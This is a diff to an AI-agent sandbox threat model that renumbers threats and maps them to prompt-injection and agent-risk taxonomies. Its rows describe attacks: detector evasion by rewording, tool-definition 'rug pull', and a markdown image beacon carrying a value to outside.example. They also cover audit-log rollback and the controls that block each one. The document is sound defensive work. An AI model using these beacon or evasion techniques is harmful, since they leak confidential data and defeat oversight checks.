@@ -30,7 +30,7 @@ injection also carries MITRE ATLAS `AML.T0051`.
 | Taxonomy item | Our threats | Status |
 |---|---|---|
 | LLM01 Prompt injection | T4, T17, T20 | covered (detection is defence in depth; the action rules carry the guarantee) |
-| LLM02 Sensitive information disclosure | T3, T5–T8, T16 | covered |
+| LLM02 Sensitive information disclosure | T3, T5–T8, T16, T21 | covered |
 | LLM03 Supply chain | T19 | tool definitions pinned; kit vendored unmodified, dependencies locked (`uv.lock`) |
 | LLM05 Improper output handling | T7, T15 | covered |
 | LLM06 Excessive agency | T1, T2, T9, T10, T12 | covered (least privilege, business rules, step-up) |
@@ -39,7 +39,7 @@ injection also carries MITRE ATLAS `AML.T0051`.
 | AG-T2 Tool misuse · AG-T3 Privilege compromise | T2, T3, T5–T11, T15, T19 | covered |
 | AG-T4 Resource overload | T14, T18 | covered |
 | AG-T6 Intent breaking and goal manipulation | T4, T9, T12, T17, T20 | covered |
-| AG-T8 Repudiation and untraceability | T11, T13 | covered (signed audit chain) |
+| AG-T8 Repudiation and untraceability | T11, T13, T22 | covered (signed audit chain) |
 | AG-T9 Identity spoofing | T1 | covered |
 | AG-T10 Overwhelming human in the loop | — | step-ups are rare by design (0% on benign runs); a careless approver is a residual risk |
 | AG-T1, T5, T7, T11–T15 | — | memory, hallucination, model deception, code execution and agent-to-agent channels are not in the sandbox's tool surface |
@@ -68,8 +68,8 @@ injection also carries MITRE ATLAS `AML.T0051`.
 | T19 | LLM03 Supply chain; AG-T2 | Tool definition swapped after approval ("rug pull", tool poisoning) | the tool server changes a tool's description to carry instructions | hash of description, input schema and catalogue entry | tool pinning (`toolpins.py`), change written to the signed chain | — | STEP_UP (upstream change), MONITOR (catalogue change) |
 | T20 | LLM01; AG-T6 | Detector evaded by adaptive rewording | synonyms, questions, invisible or look-alike characters | none at the detector | flow rules on the action (T5 to T10) | Rule-of-Two mode: external egress after untrusted content + Confidential data | BLOCK for data, money, privilege; STEP_UP in Rule-of-Two mode |
 | T18 | LLM10; AG-T4 | Detector exhaustion | a multi-megabyte output | output size | head/tail scanned, sanitized and fingerprinted within a fixed budget; the run is then treated as having seen untrusted text | P-EGR-5: egress after an unfingerprinted Confidential/Restricted output is decided as if it carried that class | later writes STEP_UP; external egress BLOCK |
-| T19 | LLM02; AG-T2 | Link / image beacon | an internal e-mail or ticket reply whose body embeds `![x](https://outside.example/p.png?d=<value>)` | outbound text | every link to an outside host in a message body is a second destination: classified values in its URL are decided as external egress | P-EGR-6 | external-class decision (BLOCK for Confidential/Restricted) |
-| T20 | AG-T8 | Log rollback / stolen signing key | restore an older signed head after truncating, or re-sign a rewritten log with the stolen broker key | audit files | optional witness (`KRYPTONITE_AUDIT_WITNESS`): a second Ed25519 key on a separate volume countersigns checkpoints; `kryptonite-audit verify --witness` requires each one in the log | — | verify fails, names the checkpoint |
+| T21 | LLM02; AG-T2 | Link / image beacon | an internal e-mail or ticket reply whose body embeds `![x](https://outside.example/p.png?d=<value>)` | outbound text | every link to an outside host in a message body is a second destination: classified values in its URL are decided as external egress | P-EGR-6 | external-class decision (BLOCK for Confidential/Restricted) |
+| T22 | AG-T8 | Log rollback / stolen signing key | restore an older signed head after truncating, or re-sign a rewritten log with the stolen broker key | audit files | optional witness (`KRYPTONITE_AUDIT_WITNESS`): a second Ed25519 key on a separate volume countersigns checkpoints; `kryptonite-audit verify --witness` requires each one in the log | — | verify fails, names the checkpoint |
 
 ## Four egress routes
 
